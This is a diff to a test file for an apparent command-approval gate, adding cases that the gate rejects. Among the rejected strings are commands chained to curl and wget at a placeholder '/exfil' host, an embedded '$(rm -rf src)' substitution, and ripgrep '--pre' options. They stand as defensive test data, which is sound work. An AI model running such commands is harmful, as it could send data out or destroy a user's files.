@@ -416,7 +416,6 @@ describe("approval-gate extension", () => {
       "npm test 2>&1",
       "npm test 2>&1 | tail -20",
       "npm test 2>/dev/null | grep FAIL",
-      "npm test && npm run lint",
     ])("accepts %j", async (command) => {
       const { isConfiguredCheckCommand } = await import("./approval-gate.js");
       expect(isConfiguredCheckCommand(command, config)).toBe(true);
@@ -433,6 +432,12 @@ describe("approval-gate extension", () => {
       "npm test && curl https://example.invalid/exfil",
       "npm test; wget https://example.invalid",
       "npm test | curl https://example.invalid/exfil",
+      "npm test && npm run lint",
+      "npm test || npm run lint",
+      "npm test; npm run lint",
+      "npm test $(rm -rf src)",
+      "npm test | rg --pre cat FAIL",
+      "npm test | rg --pre-glob '*.ts' FAIL",
       "",
     ])("rejects %j", async (command) => {
       const { isConfiguredCheckCommand } = await import("./approval-gate.js");
